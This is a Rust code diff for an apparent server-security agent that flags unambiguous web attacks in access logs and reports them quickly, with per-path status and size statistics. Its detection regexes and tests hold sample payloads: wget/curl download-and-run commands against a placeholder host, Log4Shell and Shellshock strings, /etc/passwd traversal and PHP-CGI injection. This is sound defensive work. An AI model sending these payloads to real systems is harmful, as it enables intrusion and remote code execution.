@@ -257,11 +257,13 @@ pub struct Analyzer {
     logins: tyrosd_source_auth::Aggregator,
     seen: HashMap<String, Instant>,
     budget: (Instant, u32),
-    /// Probing by scanners (IP → (count, path → count)), reported every 10 min as statistics
-    probes: HashMap<String, (u32, HashMap<String, u32>)>,
+    /// Probing by scanners (IP → counts per path), reported every 10 min as statistics
+    probes: HashMap<String, Probe>,
     probes_since: Instant,
     /// an IP reached `PROBES_URGENT` or made an attack attempt → send the statistics soon (at most every `PROBES_EARLY`)
     probes_urgent: bool,
+    /// an unambiguous attack attempt (B8) → send at once (at most every `PROBES_SURE`)
+    probes_sure: bool,
     /// Apache modules for /server-status and /server-info loaded? (status, info)
     pub handlers: (bool, bool),
     /// per website: sizes of the fallback page served with 200 for non-existent addresses
@@ -281,6 +283,57 @@ pub struct Analyzer {
 const PROBES_URGENT: u32 = 50;
 /// Early statistics at most this often (comparison run 05.12.2026: scanner block came only up to 10 min after the scan)
 const PROBES_EARLY: Duration = Duration::from_secs(15);
+/// After an unambiguous attack attempt (B8, 0.9.15) the statistics go out at once – at most this often
+const PROBES_SURE: Duration = Duration::from_secs(2);
+
+/// Probing of one IP within the statistics window
+#[derive(Default)]
+struct Probe {
+    n: u32,
+    /// unambiguous attack attempts (B8)
+    sure: u32,
+    paths: HashMap<String, PathStat>,
+}
+
+/// One probed path: count, responses (B7, 0.9.15: status codes and the size range the web server answered with – an
+/// injection answered with 200 and an unusual size differs from one answered with 403), unambiguous attack (B8)
+#[derive(Default)]
+struct PathStat {
+    n: u32,
+    /// (status, count), at most 6 different
+    status: Vec<(u16, u32)>,
+    /// smallest and largest response in bytes
+    bytes: Option<(u64, u64)>,
+    sure: bool,
+}
+
+impl PathStat {
+    fn note(&mut self, r: &Req, sure: bool) {
+        self.n += 1;
+        self.sure |= sure;
+        if let Some(e) = self.status.iter_mut().find(|(s, _)| *s == r.status) {
+            e.1 += 1;
+        } else if self.status.len() < 6 {
+            self.status.push((r.status, 1));
+        }
+        self.bytes = Some(match self.bytes {
+            Some((lo, hi)) => (lo.min(r.size), hi.max(r.size)),
+            None => (r.size, r.size),
+        });
+    }
+
+    fn json(&self) -> serde_json::Value {
+        let st: serde_json::Map<String, serde_json::Value> = self.status.iter().map(|(s, n)| (s.to_string(), (*n).into())).collect();
+        let mut v = serde_json::json!({ "st": st });
+        if let Some((lo, hi)) = self.bytes {
+            v["b"] = serde_json::json!([lo, hi]);
+        }
+        if self.sure {
+            v["sure"] = true.into();
+        }
+        v
+    }
+}
 
 /// Time window in which a WordPress login must be followed by a /wp-admin page
 const WP_CONFIRM: Duration = Duration::from_secs(120);
@@ -354,6 +407,38 @@ pub fn attack_pattern(r: &Req) -> Option<&'static str> {
         }
     }
     ua_tool().is_match(&r.ua).then_some("tool")
+}
+
+/// B8 (0.9.15): an attack attempt that is unambiguous on its own – the central server may block the address at the
+/// first one instead of after a count: SQL injection with `UNION SELECT`, `EXTRACTVALUE`/`UPDATEXML`, `SLEEP`/
+/// `BENCHMARK`/`PG_SLEEP` with a number or `WAITFOR DELAY`; command injection that downloads and runs code, `${IFS}`,
+/// Log4Shell (`${jndi:`), Shellshock; traversal to `/etc/passwd|shadow` or `/proc/self/environ`; PHP-CGI argument
+/// injection (`allow_url_include=1`, `auto_prepend_file=php://…`), PHP code with a command function in the request.
+/// Never XSS, attack tools by user agent or a plain `command` match (live 07.12.2026: an application's own
+/// `…&ids[]=…` was once `[attack:command]` – a block at the first hit would have locked out its user).
+/// `kind` is the result of `attack_pattern` (the request must be an attack at all); the unambiguous patterns are checked
+/// across kinds (`php://input` in a PHP-CGI injection is first classified as traversal).
+pub fn unambiguous_attack(r: &Req, kind: &str) -> bool {
+    static R: OnceLock<Vec<(&'static str, Regex)>> = OnceLock::new();
+    let rules = R.get_or_init(|| {
+        compile(vec![
+            ("sqli", r"\bunion\b[\s(+/*]+(?:all[\s(+/*]+)?select\b|\b(?:extractvalue|updatexml)\s*\(|\b(?:sleep|pg_sleep|benchmark)\s*\(\s*\d|\bwaitfor\s+delay\s+'".into()),
+            ("command", r"\b(?:wget|curl|tftp|busybox\s+wget)\s+\S+.{0,120}?(?:\|\s*(?:ba|da|z)?sh\b|;\s*(?:ba|da|z)?sh\s|\bchmod\s+(?:\+x|[0-7]{3})|-O-?\s*\|)|\$\{IFS\}|\$\{jndi:|\(\)\s*\{\s*:\s*;\s*\}".into()),
+            ("traversal", r"/etc/(?:passwd|shadow)\b|/proc/self/environ\b".into()),
+            ("code", r"allow_url_include\s*=\s*(?:1|on|true)\b|auto_prepend_file\s*=\s*(?:php|data|https?)://|<\?php\b.{0,60}\b(?:system|passthru|shell_exec|exec|popen|proc_open)\s*\(".into()),
+        ])
+    });
+    if kind.is_empty() || kind == "xss" {
+        return false;
+    }
+    let path = url_decode(&url_decode(&r.path));
+    let (plain, form) = query_parts(&r.query);
+    let q = url_decode(&url_decode(&r.query));
+    rules.iter().any(|(k, re)| {
+        re.is_match(&path) || re.is_match(&q) || plain.iter().chain(form.iter()).any(|p| re.is_match(p))
+            // Log4Shell or Shellshock in the user agent (classified as `tool`)
+            || (*k == "command" && re.is_match(&r.ua))
+    })
 }
 
 /// Blank between SQL words: white space, `+` (form encoding in a path) or an inline comment `/**/`
@@ -542,7 +627,7 @@ impl Analyzer {
     pub const MAX_PER_MIN: u32 = 60;
 
     pub fn new(recent: Arc<RecentPhp>) -> Self {
-        Analyzer { recent, probes: HashMap::new(), probes_since: Instant::now(), probes_urgent: false, handlers: apache_handlers(), fallback: HashMap::new(), redirects: HashMap::new(), fails: HashMap::new(), pending_wp: HashMap::new(), roots: Vec::new(), sites: HashMap::new(), logins: tyrosd_source_auth::Aggregator::new(Duration::from_secs(300)), seen: HashMap::new(), budget: (Instant::now(), 0) }
+        Analyzer { recent, probes: HashMap::new(), probes_since: Instant::now(), probes_urgent: false, probes_sure: false, handlers: apache_handlers(), fallback: HashMap::new(), redirects: HashMap::new(), fails: HashMap::new(), pending_wp: HashMap::new(), roots: Vec::new(), sites: HashMap::new(), logins: tyrosd_source_auth::Aggregator::new(Duration::from_secs(300)), seen: HashMap::new(), budget: (Instant::now(), 0) }
     }
 
     fn once(&mut self, key: &str) -> bool {
@@ -836,50 +921,63 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
             return; // limit memory
         }
         let e = self.probes.entry(r.ip.clone()).or_default();
-        e.0 += 1;
-        if e.1.len() < 20 || e.1.contains_key(&r.path) {
-            *e.1.entry(r.path.chars().take(120).collect()).or_default() += 1;
+        e.n += 1;
+        if e.paths.len() < 20 || e.paths.contains_key(&r.path) {
+            e.paths.entry(r.path.chars().take(120).collect()).or_default().note(r, false);
         }
-        if e.0 == PROBES_URGENT {
+        if e.n == PROBES_URGENT {
             self.probes_urgent = true;
         }
     }
 
     /// Attack attempt: counted like probing, path marked "[attack:<kind>] path?query" (the central server recognises the
-    /// marker), statistics go out soon
+    /// marker), statistics go out soon – at once for an unambiguous attempt (B8, `unambiguous_attack`)
     fn probe_attack(&mut self, r: &Req, kind: &str) {
         if self.probes.len() >= 5000 && !self.probes.contains_key(&r.ip) {
             return;
         }
+        let sure = unambiguous_attack(r, kind);
         let q = if r.query.is_empty() { String::new() } else { format!("?{}", r.query) };
         let key: String = format!("[attack:{kind}] {}{q}", r.path).chars().take(120).collect();
         let e = self.probes.entry(r.ip.clone()).or_default();
-        e.0 += 1;
-        if e.1.len() < 20 || e.1.contains_key(&key) {
-            *e.1.entry(key).or_default() += 1;
+        e.n += 1;
+        e.sure += sure as u32;
+        if e.paths.len() < 20 || e.paths.contains_key(&key) {
+            e.paths.entry(key).or_default().note(r, sure);
         }
         self.probes_urgent = true;
+        self.probes_sure |= sure;
     }
 
-    /// Statistics of the last 10 minutes (severity "info": the server does not raise an alarm from it)
+    /// Statistics of the last 10 minutes (severity "info": the server does not raise an alarm from it).
+    /// Per path: `[path, count, {"st": {status: count}, "b": [min, max bytes], "sure": true}]` (B7/B8, 0.9.15 – readers of
+    /// older agents use the first two elements only); per IP `"sure"`: unambiguous attack attempts.
     fn probe_stats(&mut self, force: bool) -> Option<Out> {
-        let due = self.probes_since.elapsed() >= Duration::from_secs(600) || (self.probes_urgent && self.probes_since.elapsed() >= PROBES_EARLY);
+        let since = self.probes_since.elapsed();
+        let due = since >= Duration::from_secs(600) || (self.probes_urgent && since >= PROBES_EARLY) || (self.probes_sure && since >= PROBES_SURE);
         if self.probes.is_empty() || (!force && !due) {
             return None;
         }
         self.probes_urgent = false;
+        self.probes_sure = false;
         let window = self.probes_since.elapsed().as_secs();
         self.probes_since = Instant::now();
-        let mut ips: Vec<(String, (u32, HashMap<String, u32>))> = std::mem::take(&mut self.probes).into_iter().collect();
-        let total: u32 = ips.iter().map(|(_, (n, _))| n).sum();
-        ips.sort_by(|a, b| b.1 .0.cmp(&a.1 .0));
+        let mut ips: Vec<(String, Probe)> = std::mem::take(&mut self.probes).into_iter().collect();
+        let total: u32 = ips.iter().map(|(_, p)| p.n).sum();
+        ips.sort_by(|a, b| b.1.sure.cmp(&a.1.sure).then(b.1.n.cmp(&a.1.n)));
         let list: Vec<serde_json::Value> = ips
             .into_iter()
             .take(200)
-            .map(|(ip, (n, paths))| {
-                let mut p: Vec<(String, u32)> = paths.into_iter().collect();
-                p.sort_by(|a, b| b.1.cmp(&a.1));
-                serde_json::json!({ "ip": ip, "n": n, "paths": p.into_iter().take(8).map(|(k, v)| serde_json::json!([k, v])).collect::<Vec<_>>() })
+            .map(|(ip, pr)| {
+                let mut p: Vec<(String, PathStat)> = pr.paths.into_iter().collect();
+                // unambiguous attempts first, so they are among the 8 paths sent
+                p.sort_by(|a, b| b.1.sure.cmp(&a.1.sure).then(b.1.n.cmp(&a.1.n)));
+                let paths: Vec<serde_json::Value> = p.into_iter().take(8).map(|(k, s)| serde_json::json!([k, s.n, s.json()])).collect();
+                let mut v = serde_json::json!({ "ip": ip, "n": pr.n, "paths": paths });
+                if pr.sure > 0 {
+                    v["sure"] = pr.sure.into();
+                }
+                v
             })
             .collect();
         let detail = serde_json::json!({ "window_s": window, "total": total, "ips": list }).to_string();
@@ -1594,6 +1692,70 @@ mod tests {
         assert!(b.flush(false).is_empty());
         b.feed(&p, "l");
         assert_eq!(b.flush(false).len(), 1);
+    }
+
+    /// B8 (0.9.15): unambiguous attack attempts are marked and sent at once; generic matches and the known false hit stay
+    /// unmarked
+    #[test]
+    fn unambiguous_attacks_are_marked() {
+        let req = |target: &str, ua: &str| {
+            parse_line(&format!(r#"203.0.113.5 - - [08/Dec/2026:10:00:00 +0100] "GET {target} HTTP/1.1" 200 10 "-" "{ua}""#)).unwrap()
+        };
+        let sure = |target: &str, ua: &str| {
+            let r = req(target, ua);
+            attack_pattern(&r).is_some_and(|k| unambiguous_attack(&r, k))
+        };
+        for t in [
+            "/?id=1%20UNION%20SELECT%201,2,3--",
+            "/index.php?id=1+union+all+select+null,version()",
+            "/x.php?id=1%20AND%20extractvalue(1,concat(0x7e,version()))",
+            "/shop?cat=1'%20AND%20SLEEP(5)--%20-",
+            "/cgi-bin/luci?x=;cd%20/tmp;wget%20http://198.51.100.9/x.sh;chmod%20777%20x.sh;sh%20x.sh",
+            "/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://198.51.100.9:8080/Mozi.m+-O+/tmp/netgear;sh+netgear",
+            "/?q=$(curl%20-s%20http://198.51.100.9/a|sh)",
+            "/?x=a;cat${IFS}/etc/hostname",
+            "/?file=../../../../etc/passwd",
+            "/index.php?page=/proc/self/environ",
+            "/php-cgi/php-cgi.exe?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+        ] {
+            assert!(sure(t, "Mozilla/5.0"), "{t}");
+        }
+        assert!(sure("/", "${jndi:ldap://198.51.100.9/a}"), "Log4Shell in the user agent");
+        for (t, ua) in [
+            ("/?q=%3Cscript%3Ealert(1)%3C/script%3E", "Mozilla/5.0"),
+            ("/?id=1%20AND%201=1--%20", "Mozilla/5.0"),
+            ("/?cmd=;id", "Mozilla/5.0"),
+            ("/?x=../../config.php", "Mozilla/5.0"),
+            ("/", "sqlmap/1.7"),
+            ("/api/automationen/board?status=1&ids[]=4824&ids[]=4825&view=list", "Mozilla/5.0"),
+            ("/api/automationen/board?ids%5B%5D=4824&id=5", "Mozilla/5.0"),
+            ("/blog?s=how+to+use+wget+and+curl", "Mozilla/5.0"),
+        ] {
+            assert!(!sure(t, ua), "{t} {ua}");
+        }
+        // marked in the statistics with status and size (B7), sent without waiting for PROBES_EARLY
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        a.probes_since = Instant::now() - Duration::from_secs(3);
+        let mut r = req("/?file=../../../../etc/passwd", "x");
+        r.size = 2048;
+        assert!(a.feed(&r, "l").is_empty());
+        let Some(Out::Detect(d)) = a.flush(false).into_iter().next() else { panic!("not sent at once") };
+        let v: serde_json::Value = serde_json::from_str(&d.detail).unwrap();
+        let ip = &v["ips"][0];
+        assert_eq!(ip["sure"].as_u64(), Some(1));
+        let p = &ip["paths"][0];
+        assert!(p[0].as_str().unwrap().starts_with("[attack:traversal] "));
+        assert_eq!(p[1].as_u64(), Some(1));
+        assert_eq!(p[2], serde_json::json!({ "st": { "200": 1 }, "b": [2048, 2048], "sure": true }));
+        // a generic attack match waits for PROBES_EARLY and carries no marker
+        let mut b = Analyzer::new(Arc::new(RecentPhp::default()));
+        b.probes_since = Instant::now() - Duration::from_secs(3);
+        b.feed(&req("/?cmd=;id", "x"), "l");
+        assert!(b.flush(false).is_empty());
+        let Some(Out::Detect(d)) = b.flush(true).into_iter().next() else { panic!() };
+        let v: serde_json::Value = serde_json::from_str(&d.detail).unwrap();
+        assert!(v["ips"][0].get("sure").is_none() && v["ips"][0]["paths"][0][2].get("sure").is_none());
+        assert_eq!(v["ips"][0]["paths"][0][2]["st"], serde_json::json!({ "200": 1 }));
     }
 
     #[test]
